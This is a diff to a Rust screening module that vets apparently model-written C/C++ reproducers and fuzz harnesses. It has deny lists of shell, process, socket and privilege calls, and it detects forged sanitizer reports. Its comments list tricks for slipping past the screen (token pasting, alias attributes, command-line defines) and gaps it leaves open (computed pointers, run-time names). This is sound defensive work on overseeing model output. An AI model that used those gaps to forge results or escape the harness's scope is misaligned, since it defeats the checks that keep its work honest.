@@ -6,31 +6,55 @@
 //!
 //! A run is judged on the reports it prints, so a reproducer prints none
 //! of its own and touches neither the sanitizer's runtime nor the
-//! coverage runtime. C and C++ sources are read the way the compiler
-//! reads them (spliced lines, comments, literals, include arguments):
-//! every file the compilers take as C, C++ or Objective-C is held to the
-//! C rules, whatever it is meant to hold. A fuzz harness is held to
-//! rules of its own on top of them (`screen_harness`).
+//! coverage runtime. C and C++ sources are read the way the compilers
+//! read them: line ends, spliced lines, comments, literals, directives
+//! (`#`, `%:`) and the files includes name. A source the compilers read
+//! differently by language mode (a raw string, a digit separator, a
+//! trigraph) is refused rather than read one way, every file the
+//! compilers take as C, C++ or Objective-C is held to the C rules,
+//! whatever it is meant to hold, and no build compiles a file under other
+//! rules than its name gives it. A fuzz harness is held to rules of its
+//! own on top of them (`screen_harness`).
+//!
+//! The screen keeps the line visible; it is not a sandbox. A name or a
+//! report assembled at run time, a call through a computed pointer and a
+//! file a shell command writes still pass it: the network-less containers
+//! and the judge's evidence are what enforce the scope.
 
-/// Functions a reproducer may not call (C and C++ sources, checked as
-/// whole identifiers followed by `(`); a model-written fuzz harness may
-/// not even name them.
+use std::collections::HashSet;
+
+use crate::tools::REPRO_DIR;
+
+/// Functions a reproducer may not use: in C and C++ sources, wherever the
+/// name could be the function (called, its address taken or handed on);
+/// in a patch's test, where it is called. GCC's builtins and the C
+/// library's own names for them are the same functions (`function_of`).
 pub const DENIED_CALLS: &[&str] = &[
-    "system", "popen", "execve", "execv", "execvp", "execl", "execlp", "execle", "execvpe", "execveat", "fexecve", "posix_spawn", "posix_spawnp",
-    "fork", "vfork", "clone", "socket", "connect", "bind", "listen", "accept", "sendto", "recvfrom", "dlopen", "dlsym",
-    "ptrace", "mount", "chroot", "setuid", "setgid", "reboot", "kexec_load", "init_module", "ioperm", "iopl", "syscall",
+    // Processes and shells.
+    "system", "popen", "wordexp", "execve", "execv", "execvp", "execl", "execlp", "execle", "execvpe", "execveat", "fexecve", "posix_spawn", "posix_spawnp", "pidfd_spawn", "pidfd_spawnp",
+    "fork", "vfork", "_Fork", "clone", "clone3", "daemon", "syscall",
+    // Sockets.
+    "socket", "socketpair", "connect", "bind", "listen", "accept", "accept4", "sendto", "recvfrom",
+    // Loading code.
+    "dlopen", "dlmopen", "dlsym", "dlvsym",
+    // The system and privileges.
+    "ptrace", "mount", "umount", "umount2", "chroot", "pivot_root", "unshare", "setns", "setuid", "setgid", "seteuid", "setegid", "setreuid", "setregid", "setresuid", "setresgid",
+    "reboot", "kexec_load", "kexec_file_load", "init_module", "finit_module", "delete_module", "ioperm", "iopl",
 ];
 
-/// The extensions the compilers take as C, C++ or Objective-C source or
+/// The extensions the compilers take as C, C++, Objective-C or one of
+/// clang's C-family languages (modules, CUDA, HIP, OpenCL), source or
 /// header, compared in lower case (`.C`, `.H` and `.M` among them).
-pub const C_EXTENSIONS: &[&str] = &["c", "i", "h", "cc", "cp", "cxx", "cpp", "c++", "ii", "hh", "hp", "hxx", "hpp", "h++", "tcc", "inc", "inl", "ipp", "m", "mm", "mi", "mii"];
+pub const C_EXTENSIONS: &[&str] = &[
+    "c", "i", "h", "cc", "cp", "cxx", "cpp", "c++", "ii", "hh", "hp", "hxx", "hpp", "h++", "tcc", "inc", "inl", "ipp", "m", "mm", "mi", "mii", "cppm", "ccm", "cxxm", "c++m", "cu", "cuh", "hip", "cl", "clcpp",
+];
 
 /// The sources among them: what a harness, one file reaching the project
 /// through its headers, never includes.
-const SOURCE_EXTENSIONS: &[&str] = &["c", "i", "cc", "cp", "cxx", "cpp", "c++", "ii", "m", "mm", "mi", "mii"];
+const SOURCE_EXTENSIONS: &[&str] = &["c", "i", "cc", "cp", "cxx", "cpp", "c++", "ii", "m", "mm", "mi", "mii", "cppm", "ccm", "cxxm", "c++m", "cu", "hip", "cl", "clcpp"];
 
-/// The extensions of assembler sources, which make calls no C rule sees.
-const ASSEMBLER_EXTENSIONS: &[&str] = &[".s", ".S", ".sx"];
+/// Sources no C rule reads: assembler, and LLVM's own code.
+const NOT_C_SOURCES: &[&str] = &[".s", ".S", ".sx", ".ll", ".bc"];
 
 /// Identifier prefixes of the sanitizer and coverage runtimes' own
 /// interfaces. A definition changes the configuration a run is judged in
@@ -41,7 +65,13 @@ pub const RUNTIME_PREFIXES: &[&str] = &["__asan_", "__ubsan_", "__lsan_", "__msa
 
 /// The words a report a run is judged on begins with: a sanitizer's,
 /// libFuzzer's, and (with `failed`) the C library's assertion message.
-const HEADLINES: &[&str] = &["AddressSanitizer", "LeakSanitizer", "ThreadSanitizer", "MemorySanitizer", "UndefinedBehaviorSanitizer", "runtime error:", "SUMMARY:", "ERROR: libFuzzer"];
+/// A sanitizer's closing `SUMMARY:` line names its sanitizer, so the
+/// sanitizers' names cover it.
+const HEADLINES: &[&str] = &["AddressSanitizer", "LeakSanitizer", "ThreadSanitizer", "MemorySanitizer", "UndefinedBehaviorSanitizer", "runtime error:", "ERROR: libFuzzer"];
+
+/// The names a report's first words carry, as a source would spell them
+/// in code that `#` makes a string of (`#define S(x) #x`).
+const REPORT_NAMES: &[&str] = &["AddressSanitizer", "LeakSanitizer", "ThreadSanitizer", "MemorySanitizer", "UndefinedBehaviorSanitizer", "libFuzzer"];
 
 /// The report headline a text carries, if any.
 fn headline_in(text: &str) -> Option<&'static str> {
@@ -110,30 +140,113 @@ pub fn screen_run(commands: &str, project: &str) -> Option<String> {
 /// Compiler flags that alter how the *project's* sources are compiled
 /// (injected headers, plugins, wrappers): a reproducer must call the code as
 /// built, not rebuild it with different definitions.
-pub const DENIED_FLAGS: &[&str] = &["-include", "-imacros", "-fplugin", "-wrapper", "-Xclang -load", "-fpass-plugin", "-Wp,"];
+pub const DENIED_FLAGS: &[&str] = &["-include", "-imacros", "--include", "--imacros", "-fplugin", "-wrapper", "-Xclang -load", "-fpass-plugin", "-Wp,"];
 
-/// Returns the offending flag in a build/run command, if any.
+/// The denied flags that also take their argument joined to them
+/// (`-includeshim.h`, `-include-pch`, `-fplugin-arg-…`).
+const JOINED_FLAGS: &[&str] = &["-include", "-imacros", "--include", "--imacros", "-fplugin", "-fpass-plugin"];
+
+/// The compilers a command word names, with a target prefix
+/// (`x86_64-linux-gnu-gcc`) or a version (`clang-18`) or not.
+const COMPILERS: &[&str] = &["cc", "gcc", "g++", "c++", "clang", "clang++", "cpp", "tcc", "icc", "icx", "icpx", "c89", "c99", "ccache", "distcc"];
+
+/// A shell word as the shell hands it on: quotes and backslashes gone.
+fn unquoted(word: &str) -> String {
+    word.chars().filter(|c| !matches!(c, '\'' | '"' | '\\')).collect()
+}
+
+/// `NAME=VALUE`: a shell assignment, or a make variable.
+fn assignment(word: &str) -> Option<(&str, &str)> {
+    let (name, value) = word.split_once('=')?;
+    let mut chars = name.chars();
+    (chars.next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_') && chars.all(|c| c.is_ascii_alphanumeric() || c == '_')).then_some((name, value))
+}
+
+/// Whether a word names a compiler: `cc`, `/usr/bin/clang-18`, `$CC`, `${CXX:-c++}`.
+fn is_compiler(word: &str) -> bool {
+    let w = word.trim_start_matches('$').trim_start_matches('{');
+    let w = w.split([':', '}']).next().unwrap_or(w);
+    if matches!(w, "CC" | "CXX" | "CPP" | "HOSTCC" | "BUILD_CC") {
+        return true;
+    }
+    let base = w.rsplit('/').next().unwrap_or(w);
+    let core = base.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.' || c == '-');
+    let core = core.rsplit('-').next().unwrap_or(core);
+    COMPILERS.contains(&base) || COMPILERS.contains(&core)
+}
+
+/// A compiler word that makes the compiler read a file under other rules
+/// than its name gave it in the screen: a language override, an assembler
+/// or LLVM source, options read from a file, a language standard whose
+/// comments differ (C90 has no `//` comment) or traditional preprocessing,
+/// and options handed past the driver.
+fn rereads(w: &str) -> bool {
+    w.starts_with("-x")
+        || w.starts_with("--language")
+        || (w.starts_with('@') && w.len() > 1)
+        || w.starts_with("-traditional")
+        || matches!(w, "-ansi" | "--ansi" | "-std=c89" | "-std=c90" | "--std=c89" | "--std=c90" | "-std=iso9899:1990" | "-std=iso9899:199409" | "-Xclang" | "-Xpreprocessor")
+        || NOT_C_SOURCES.iter().any(|e| w.ends_with(e) && w.len() > e.len())
+}
+
+/// A definition on the command line (`-Dgo=system`) whose value names a
+/// function a reproducer may not use, or the runtimes' interface: the
+/// source would use the name the screen never saw.
+fn defines_denied(word: &str) -> bool {
+    let Some(def) = word.strip_prefix("-D") else { return false };
+    let value = def.split_once('=').map(|(_, v)| v).unwrap_or("");
+    value.split(|c: char| !(c.is_ascii_alphanumeric() || c == '_' || c == '$')).any(|n| listed(DENIED_CALLS, n) || RUNTIME_PREFIXES.iter().any(|p| n.starts_with(p)) || n.starts_with("LLVMFuzzer"))
+}
+
+/// Returns the offending flag in a build/run command, if any: a denied
+/// flag anywhere; in a compiler's command (and in the values a command
+/// assigns, `X=-x`), a word that makes the compiler read a file under
+/// other rules than the screen did, or a definition of a denied name.
 pub fn screen_command(cmd: &str) -> Option<String> {
+    let words: Vec<String> = cmd.split_whitespace().map(unquoted).collect();
     for f in DENIED_FLAGS {
-        if cmd.split_whitespace().any(|w| w == *f || w.starts_with(&format!("{f}=")) || (f.ends_with(',') && w.starts_with(f))) || (f.contains(' ') && cmd.contains(f)) {
+        let hit = if f.contains(' ') {
+            words.join(" ").contains(f)
+        } else {
+            words.iter().any(|w| w == f || w.starts_with(&format!("{f}=")) || (f.ends_with(',') && w.starts_with(f)) || (JOINED_FLAGS.contains(f) && w.starts_with(f)))
+        };
+        if hit {
             return Some(f.trim_end_matches(',').to_string());
         }
     }
-    // A language override compiles a file under rules other than those its
-    // name gave it in the screen, and an assembler source makes calls no C
-    // rule sees.
-    let word = |w: &str| w.trim_matches(|c| c == '\'' || c == '"').to_string();
-    if let Some(w) = cmd.split_whitespace().map(word).find(|w| w.starts_with("-x") || w.starts_with("--language")) {
-        return Some(w);
+    for segment in cmd.split([';', '|', '&', '\n', '(', ')', '`']) {
+        let words: Vec<String> = segment.split_whitespace().map(unquoted).collect();
+        for w in &words {
+            if let Some((_, value)) = assignment(w).filter(|(_, v)| rereads(v) || defines_denied(v)) {
+                return Some(value.to_string());
+            }
+        }
+        if !words.iter().any(|w| is_compiler(w)) {
+            continue;
+        }
+        if let Some(w) = words.iter().find(|w| rereads(w) || defines_denied(w)) {
+            return Some(w.clone());
+        }
+        // `-D NAME=VALUE`, the definition in a word of its own.
+        if let Some(pair) = words.windows(2).find(|p| p[0] == "-D" && defines_denied(&format!("-D{}", p[1]))) {
+            return Some(format!("-D{}", pair[1]));
+        }
     }
-    cmd.split_whitespace().map(word).find(|w| ASSEMBLER_EXTENSIONS.iter().any(|e| w.ends_with(e) && w.len() > e.len()))
+    None
 }
 
-/// Whether a flag `screen_command` returned compiles a file under other
-/// rules than its name's (a language override or an assembler source),
-/// rather than changing how the project's own sources are compiled.
+/// Whether a flag `screen_command` returned makes the compiler read a
+/// file under other rules than the screen did (a language, an assembler
+/// or LLVM source, options from a file, an old standard, options past the
+/// driver), rather than changing how the project's sources are compiled.
 pub fn overrides_language(flag: &str) -> bool {
-    flag.starts_with("-x") || flag.starts_with("--language") || ASSEMBLER_EXTENSIONS.iter().any(|e| flag.ends_with(e))
+    rereads(flag)
+}
+
+/// Whether a flag `screen_command` returned defines a name a reproducer
+/// may not use.
+pub fn defines_denied_name(flag: &str) -> bool {
+    defines_denied(flag)
 }
 
 /// Does `content` look like a copy of a project source (≥ half of its
@@ -160,45 +273,86 @@ pub fn is_c_file(path: &str) -> bool {
 /// Why a run is not judged on what a reproducer prints of its own.
 const FORGED: &str = "a run is judged on the reports it prints, so a reproducer prints none of its own";
 
+/// Why a source the compilers read differently by language mode is refused.
+const BY_MODE: &str = "a source is screened only where every language mode reads it alike";
+
 /// Why a reproducer file may not be written, if it may not: the
 /// offending call, identifier, literal or include of a C or C++ source,
-/// the denied word of any other file.
+/// the denied word or compiler option of any other file.
 pub fn screen(path: &str, content: &str) -> Option<String> {
     if is_c_file(path) {
-        return screen_c(&lex(content));
+        let l = lex(content, Mode::MODERN);
+        if content.contains("??/") || l.trigraph {
+            let t = if content.contains("??/") { "??/".to_string() } else { trigraph(content).unwrap_or_default() };
+            return Some(format!("the trigraph `{t}` (compilers in a strict ISO mode read it as another character and others as written, and {BY_MODE}: write `?\\?` for two question marks)"));
+        }
+        return screen_c(&l);
     }
     if let Some(bad) = script_rules(&content.to_ascii_lowercase()) {
         return Some(bad);
     }
+    if let Some(flag) = screen_command(content) {
+        return Some(format!("`{flag}` in a command the file holds ({})", command_reason(&flag)));
+    }
     forged_report(content).map(|h| format!("the text `{h}` ({FORGED})"))
+}
+
+/// Why a flag `screen_command` returned is refused, in a few words.
+pub fn command_reason(flag: &str) -> &'static str {
+    if overrides_language(flag) {
+        "it makes the compiler read a file under other rules than the ones its name gave it in the screen"
+    } else if defines_denied(flag) {
+        "it defines a name for a function a reproducer may not use"
+    } else {
+        "it changes how the project's sources are compiled"
+    }
 }
 
 /// The rules of every C and C++ source.
 fn screen_c(l: &Lexed) -> Option<String> {
-    if let Some(bad) = denied_call(l) {
-        return Some(bad);
+    if l.raw_string {
+        return Some(format!("a raw string literal (`R\"…\"`: compilers read it as a raw string or as a name and an ordinary string, by language mode, and {BY_MODE}; write an ordinary string literal)"));
     }
-    if let Some(id) = l.idents.iter().find(|i| !i.member && RUNTIME_PREFIXES.iter().any(|p| i.name.starts_with(p))) {
-        return Some(format!("`{}` (the sanitizer and coverage runtimes' own interface: defined, it changes how a run is judged; called, it makes or hides a report the build would not)", id.name));
+    if l.separator {
+        return Some(format!("a digit separator (`1'000`: compilers read it as part of a number or as a number and a character literal, by language mode, and {BY_MODE}; write the number without separators)"));
     }
-    if let Some(h) = l.strings.iter().find_map(|s| headline_in(s)) {
+    if l.strings().any(|s| s.contains("redefine_extname")) || l.streams().any(|(_, toks)| toks.iter().any(|t| t.is_ident("redefine_extname"))) {
+        return Some("`redefine_extname` (the pragma makes one function another, by a name in a pragma the screen does not read as a call)".into());
+    }
+    for (_, toks) in l.streams() {
+        if let Some(t) = names(toks).find(|t| matches!(t.text.as_str(), "asm" | "__asm" | "__asm__")) {
+            return Some(format!("`{}` (a reproducer holds no assembler: an assembler statement or name makes calls no C rule sees)", t.text));
+        }
+        if let Some(a) = attribute_names(toks).into_iter().find(|a| REDIRECTING.contains(a)) {
+            return Some(format!("the `{a}` attribute (it makes a declared function another one, named in a string the screen does not read as a call)"));
+        }
+        if pasting(toks) {
+            return Some("`##` (token pasting assembles names the screen cannot read; write each name out)".into());
+        }
+    }
+    if let Some(name) = designator(l, &|n| listed(DENIED_CALLS, n)) {
+        return Some(format!("{name}()"));
+    }
+    for (_, toks) in l.streams() {
+        if let Some(t) = names(toks).find(|t| RUNTIME_PREFIXES.iter().any(|p| t.text.starts_with(p))) {
+            return Some(format!("`{}` (the sanitizer and coverage runtimes' own interface: defined, it changes how a run is judged; called, it makes or hides a report the build would not)", t.text));
+        }
+    }
+    if let Some(h) = l.strings().find_map(headline_in) {
         return Some(format!("a string literal with `{h}` ({FORGED})"));
     }
+    if let Some(h) = l.streams().find_map(|(_, toks)| headline_tokens(toks)) {
+        return Some(format!("`{h}` written as code ({FORGED}, and `#` makes a string of a macro's argument)"));
+    }
     for inc in &l.includes {
-        match inc {
-            Include::Computed(arg) => return Some(format!("`#include {arg}` (the file a computed include names cannot be screened)")),
-            Include::Quoted(p) if !is_c_file(p) => {
-                return Some(format!("`#include \"{p}\"` (a quoted include may name a file the reproducer wrote, and what it names is compiled as C: name it as a C or C++ file, so that the C rules apply to it)"));
-            }
-            _ => {}
+        if inc.form == Form::Computed {
+            return Some(format!("`{}` (the file a computed include names cannot be screened)", inc.written()));
+        }
+        if inc.compiles() && inc.path.split('/').any(|c| c == REPRO_DIR) && !is_c_file(&inc.path) {
+            return Some(format!("`{}` (what an include names is compiled as C, and a file of the reproducer's is held to the C rules only when named as a C or C++ file)", inc.written()));
         }
     }
     None
-}
-
-/// The first denied function a source calls.
-fn denied_call(l: &Lexed) -> Option<String> {
-    DENIED_CALLS.iter().find(|name| l.idents.iter().any(|i| i.called && i.name == **name)).map(|name| format!("{name}()"))
 }
 
 /// The rules of every other file (scripts, inputs), given in lower case.
@@ -209,8 +363,16 @@ fn script_rules(lower: &str) -> Option<String> {
     ["socket", "subprocess", "os.system", "exec(", "fork("].iter().find(|n| lower.contains(**n)).map(|n| n.trim_end_matches('(').to_string())
 }
 
+/// The rules of a shell command that is no reproducer's, a project's lint
+/// command: the denied words of every file that is not C or C++. What it
+/// prints is not judged as a run.
+pub fn screen_shell(text: &str) -> Option<String> {
+    script_rules(&text.to_ascii_lowercase())
+}
+
 /// Screen for a test file a patch adds to the project's own suite. C
-/// sources are held to the calls a reproducer may not make. The other
+/// sources are held to the calls a reproducer may not make, read in every
+/// language mode where the modes read them differently. The other
 /// reproducer rules are about the reports a run is judged on, and a test
 /// is judged by its exit status: a project's tests may print their own
 /// assertion messages. Any other file is held to the denied words, less
@@ -222,7 +384,7 @@ pub fn screen_test(path: &str, content: &str, project: &str) -> Option<String> {
     let lower = path.to_ascii_lowercase();
     let is_c = [".c", ".cc", ".cpp", ".cxx", ".h", ".hpp"].iter().any(|e| lower.ends_with(e));
     if is_c {
-        return denied_call(&lex(content));
+        return readings(content).iter().find_map(denied_call);
     }
     let own = project.trim().to_ascii_lowercase();
     let text = content.to_ascii_lowercase();
@@ -234,6 +396,24 @@ pub fn screen_test(path: &str, content: &str, project: &str) -> Option<String> {
         return script_rules(&if own.is_empty() { text } else { text.replace(&own, "") });
     }
     None
+}
+
+/// The first denied function a source calls, in its code or its
+/// directives: `name(`, or `(name)(`.
+fn denied_call(l: &Lexed) -> Option<String> {
+    l.streams().find_map(|(_, toks)| (0..toks.len()).find(|k| toks[*k].ident().is_some_and(|n| listed(DENIED_CALLS, n)) && !member(toks, *k) && called(toks, *k)).map(|k| format!("{}()", toks[k].text)))
+}
+
+/// The function a name stands for: GCC's builtins (`__builtin_fork`) and
+/// the C library's own names (`__libc_system`) are the functions they
+/// name.
+fn function_of(name: &str) -> &str {
+    name.strip_prefix("__builtin_").or_else(|| name.strip_prefix("__libc_")).unwrap_or(name)
+}
+
+/// Whether a name is one of a list's, or stands for one of its functions.
+fn listed(list: &[&str], name: &str) -> bool {
+    list.contains(&name) || list.contains(&function_of(name))
 }
 
 // ---- fuzz harnesses ---------------------------------------------------------
@@ -266,28 +446,54 @@ pub const RENAMED_HOOKS: &[(&str, &str)] = &[
     ("LLVMFuzzerMutate", "ngnomes_unused_mutate"),
 ];
 
-/// What a model-written harness may not name: the ways a run ends or
-/// jumps out of the harness, so that only the target's fault (or one of
-/// libFuzzer's own ends) ends a campaign.
-const HARNESS_ENDS: &[&str] = &["exit", "_exit", "_Exit", "quick_exit", "abort", "raise", "kill", "signal", "sigaction", "longjmp", "siglongjmp", "_longjmp", "__builtin_trap", "__builtin_unreachable", "__assert_fail", "assert", "throw"];
+/// What a model-written harness may not use: the ways a run ends or jumps
+/// out of the harness (the C++ ones among them), so that only the
+/// target's fault (or one of libFuzzer's own ends) ends a campaign.
+const HARNESS_ENDS: &[&str] = &[
+    "exit", "_exit", "_Exit", "quick_exit", "abort", "terminate", "unreachable", "raise", "kill", "killpg", "tgkill", "tkill", "pthread_kill", "pthread_exit", "sigqueue", "pthread_sigqueue",
+    "signal", "sigset", "bsd_signal", "sysv_signal", "sigaction", "alarm", "ualarm", "setitimer", "timer_create", "longjmp", "siglongjmp", "_longjmp", "setcontext", "swapcontext",
+    "__builtin_trap", "__assert_fail", "__assert_perror_fail", "__assert", "_assert", "assert", "throw", "rethrow_exception", "throw_with_nested",
+];
 
-/// ... and the ways it would create files, which bound nothing a
-/// campaign of thousands of executions a second writes.
-const HARNESS_FILES: &[&str] = &["fopen", "freopen", "open", "openat", "creat", "mkstemp", "mkostemp", "mkstemps", "mkdtemp", "tmpfile", "tmpnam", "mkdir", "rename", "unlink", "remove", "truncate", "ftruncate", "link", "symlink"];
+/// ... and the ways it would open or create files, which bound nothing a
+/// campaign of thousands of executions a second writes, or change the
+/// directory the project's own paths are read from.
+const HARNESS_FILES: &[&str] = &[
+    "fopen", "fopen64", "freopen", "freopen64", "open", "open64", "openat", "openat64", "openat2", "__open_2", "__open64_2", "__openat_2", "__openat64_2", "creat", "creat64", "name_to_handle_at", "open_by_handle_at",
+    "opendir", "fdopendir", "scandir", "scandirat", "nftw", "ftw", "glob", "chdir", "fchdir",
+    "mkstemp", "mkstemp64", "mkostemp", "mkostemp64", "mkstemps", "mkstemps64", "mkostemps", "mkostemps64", "mkdtemp", "tmpfile", "tmpfile64", "tmpnam", "tmpnam_r", "tempnam",
+    "mkdir", "mkdirat", "mkfifo", "mkfifoat", "mknod", "mknodat", "rename", "renameat", "renameat2", "unlink", "unlinkat", "remove", "rmdir", "truncate", "truncate64", "ftruncate", "ftruncate64",
+    "fallocate", "fallocate64", "posix_fallocate", "posix_fallocate64", "link", "linkat", "symlink", "symlinkat",
+    // C++: file streams and the filesystem library.
+    "ofstream", "ifstream", "fstream", "basic_ofstream", "basic_ifstream", "basic_fstream", "filebuf", "basic_filebuf",
+    "copy_file", "create_directory", "create_directories", "create_symlink", "create_directory_symlink", "create_hard_link", "resize_file", "remove_all",
+];
+
+/// Attributes that make a declared function another function, named in
+/// a string the screen does not read as a call (`weakref("system")`).
+const REDIRECTING: &[&str] = &["alias", "weakref", "ifunc", "symver"];
+
+/// Attributes that run a harness's code before libFuzzer has read its
+/// options (and glibc hands a constructor the argument list libFuzzer
+/// reads), or put its data where libFuzzer reads coverage from.
+const BEFORE_MAIN: &[&str] = &["constructor", "destructor", "section", "init_priority"];
 
 /// Why a fuzz harness may not be built, if it may not. Every harness is
 /// one .c, .cc, .cpp or .cxx file held to the C rules of every reproducer
 /// source; it defines `LLVMFuzzerTestOneInput` and no `main` (cc also
 /// builds it for the replay, with code's main), includes no libFuzzer
-/// header, no source file and none of the reproducer's files, and keeps
-/// out of the loopback peer's. A model-written harness names no other
-/// libFuzzer identifier (the initializer can set every libFuzzer option,
-/// a custom mutator runs a search of its own, a driver a second fuzzer),
-/// names no denied function even uncalled, never ends the run or jumps
-/// out of it, creates no file and holds no assembler. A project harness
-/// keeps its own `abort` and `assert`, and its hooks are renamed
-/// (`RENAMED_HOOKS`). Identifiers are matched whole, outside comments,
-/// literals and include arguments; a member (`.x`, `->x`) is no mention.
+/// header, no source file, none of the reproducer's files and nothing by
+/// an absolute path, and keeps out of the loopback peer's. A
+/// model-written harness names no other libFuzzer identifier (the
+/// initializer can set every libFuzzer option, a custom mutator runs a
+/// search of its own, a driver a second fuzzer) and none of libFuzzer's
+/// internals, runs no code before libFuzzer calls it, never ends the run
+/// or jumps out of it, opens and creates no files, and climbs out of no
+/// include directory (`..`). A project harness keeps its own `abort` and
+/// `assert`, and its hooks are renamed (`RENAMED_HOOKS`). Identifiers are
+/// matched whole, outside comments, literals and include arguments; a
+/// member (`.x`, `->x`), a label, an object and a name the harness
+/// declares in an enclosing scope are not the function of that name.
 pub fn screen_harness(path: &str, content: &str, kind: HarnessKind) -> Option<String> {
     let name = path.rsplit('/').next().unwrap_or(path);
     if !HARNESS_EXTENSIONS.iter().any(|e| name.ends_with(e) && name.len() > e.len()) {
@@ -299,48 +505,61 @@ pub fn screen_harness(path: &str, content: &str, kind: HarnessKind) -> Option<St
     if let Some(private) = crate::tools::peer_private(content) {
         return Some(format!("`{private}`: the loopback peer's files are the harness's own"));
     }
-    let l = lex(content);
-    let mention = |i: &&Ident| !i.member;
-    if !l.idents.iter().filter(mention).any(|i| i.called && i.name == HARNESS_ENTRY) {
+    let l = lex(content, Mode::MODERN);
+    let code = &l.code;
+    let defines = |n: &str| (0..code.len()).any(|k| code[k].is_ident(n) && !member(code, k) && called(code, k));
+    if !defines(HARNESS_ENTRY) {
         return Some(format!("no `{HARNESS_ENTRY}`: a harness defines int {HARNESS_ENTRY}(const uint8_t *data, size_t size)"));
     }
-    if l.idents.iter().filter(mention).any(|i| i.called && i.name == "main") {
+    if defines("main") {
         return Some("`main`: libFuzzer brings the campaign's main and code the replay's, so a harness defines none".into());
     }
     for inc in &l.includes {
-        let named = inc.path();
-        let base = named.rsplit('/').next().unwrap_or(named);
-        if named.starts_with("fuzzer/") || base == "FuzzedDataProvider.h" {
-            return Some(format!("`#include {}`: cc also builds the harness for the replay, where libFuzzer's headers are not", inc.written()));
+        let base = inc.path.rsplit('/').next().unwrap_or(&inc.path);
+        if inc.path.starts_with("fuzzer/") || base == "FuzzedDataProvider.h" {
+            return Some(format!("`{}`: cc also builds the harness for the replay, where libFuzzer's headers are not", inc.written()));
         }
         if base.rsplit_once('.').is_some_and(|(_, e)| SOURCE_EXTENSIONS.contains(&e.to_ascii_lowercase().as_str())) {
-            return Some(format!("`#include {}`: a harness is one file that reaches the project through its headers, not its sources", inc.written()));
+            return Some(format!("`{}`: a harness is one file that reaches the project through its headers, not its sources", inc.written()));
         }
-        if matches!(inc, Include::Quoted(_)) && named.contains(crate::tools::REPRO_DIR) {
-            return Some(format!("`#include {}`: a harness includes none of the reproducer's files", inc.written()));
+        if inc.path.starts_with('/') {
+            return Some(format!("`{}`: a harness names its headers below the include directories `link` gives, never by an absolute path", inc.written()));
+        }
+        if inc.path.split('/').any(|c| c == REPRO_DIR) {
+            return Some(format!("`{}`: a harness includes none of the reproducer's files", inc.written()));
+        }
+        if kind == HarnessKind::Model && inc.path.split('/').any(|c| c == "..") {
+            return Some(format!("`{}`: a harness names its headers below the include directories `link` gives, without `..`", inc.written()));
         }
     }
     let hook_allowed = |n: &str| n == HARNESS_ENTRY || (kind == HarnessKind::Project && RENAMED_HOOKS.iter().any(|(h, _)| *h == n));
-    if let Some(i) = l.idents.iter().filter(mention).find(|i| i.name.starts_with("LLVMFuzzer") && !hook_allowed(&i.name)) {
-        return Some(match kind {
-            HarnessKind::Model => format!("`{}`: a harness names no libFuzzer identifier but {HARNESS_ENTRY} (the initializer can set every option libFuzzer runs with, a custom mutator or cross-over runs a search of its own, a driver runs a second fuzzer)", i.name),
-            HarnessKind::Project => format!("`{}`: a libFuzzer identifier the harness's builds do not rename", i.name),
-        });
+    for (_, toks) in l.streams() {
+        if let Some(t) = names(toks).find(|t| t.text.starts_with("LLVMFuzzer") && !hook_allowed(&t.text)) {
+            return Some(match kind {
+                HarnessKind::Model => format!("`{}`: a harness names no libFuzzer identifier but {HARNESS_ENTRY} (the initializer can set every option libFuzzer runs with, a custom mutator or cross-over runs a search of its own, a driver runs a second fuzzer)", t.text),
+                HarnessKind::Project => format!("`{}`: a libFuzzer identifier the harness's builds do not rename", t.text),
+            });
+        }
     }
     if kind == HarnessKind::Project {
         return None;
     }
-    if let Some(i) = l.idents.iter().filter(mention).find(|i| matches!(i.name.as_str(), "asm" | "__asm" | "__asm__")) {
-        return Some(format!("`{}`: a harness holds no assembler", i.name));
+    for (_, toks) in l.streams() {
+        let internal = (0..toks.len()).find(|&k| toks[k].ident().is_some_and(|w| w.starts_with("_ZN6fuzzer") || w.starts_with("__libfuzzer") || (w == "fuzzer" && toks.get(k + 1).is_some_and(|n| n.is("::")))));
+        if let Some(k) = internal {
+            return Some(format!("`{}`: libFuzzer's own internals (its options and its state) are not a harness's to touch", toks[k].text));
+        }
+        if let Some(a) = attribute_names(toks).into_iter().find(|a| BEFORE_MAIN.contains(a)) {
+            return Some(format!("the `{a}` attribute: a harness's code runs only when libFuzzer calls it (a constructor runs before libFuzzer has read its options, a section can feed libFuzzer's coverage)"));
+        }
     }
-    let lists: [(&[&str], &str); 3] = [
-        (DENIED_CALLS, "a reproducer never calls it"),
+    let lists: [(&[&str], &str); 2] = [
         (HARNESS_ENDS, "only the target's fault, or one of libFuzzer's own ends, ends a campaign"),
-        (HARNESS_FILES, "a harness creates no files (fmemopen serves an interface that takes a FILE *)"),
+        (HARNESS_FILES, "a harness opens and creates no files and stays in the work dir (fmemopen serves an interface that takes a FILE *)"),
     ];
     for (list, why) in lists {
-        if let Some(i) = l.idents.iter().filter(mention).find(|i| list.contains(&i.name.as_str())) {
-            return Some(format!("`{}`: {why}, and a harness may not even name it", i.name));
+        if let Some(name) = designator(&l, &|n| listed(list, n)) {
+            return Some(format!("`{name}`: {why}, so a harness may not name it where it could be the function"));
         }
     }
     None
@@ -351,70 +570,227 @@ pub fn screen_harness(path: &str, content: &str, kind: HarnessKind) -> Option<St
 /// reproducer's own, so one of these that is also the name of a file the
 /// agent wrote would take the project's header's place.
 pub fn quoted_includes(content: &str) -> Vec<String> {
-    lex(content).includes.into_iter().filter_map(|i| if let Include::Quoted(p) = i { Some(p) } else { None }).collect()
+    lex(content, Mode::MODERN).includes.into_iter().filter(|i| i.form == Form::Quoted && i.compiles()).map(|i| i.path).collect()
+}
+
+/// The files a source's includes name, quoted or angled, as written: what
+/// it compiles beside itself (`#embed` puts a file's bytes in an
+/// initializer and compiles nothing).
+pub fn included_files(content: &str) -> Vec<String> {
+    lex(content, Mode::MODERN).includes.into_iter().filter(|i| i.form != Form::Computed && i.compiles()).map(|i| i.path).collect()
 }
 
 // ---- reading C and C++ ------------------------------------------------------
 
-/// An identifier of a C or C++ source, outside comments, literals and
-/// include arguments.
-#[derive(Debug, Clone, PartialEq, Eq)]
-struct Ident {
-    name: String,
-    /// A member: the identifier follows `.` or `->`.
-    member: bool,
-    /// Followed by `(`: called, declared or defined as a function.
-    called: bool,
+/// What a token is.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Kind {
+    Ident,
+    Number,
+    Str,
+    Char,
+    Punct,
 }
 
-/// What an `#include` (`#include_next`, `#import`) names.
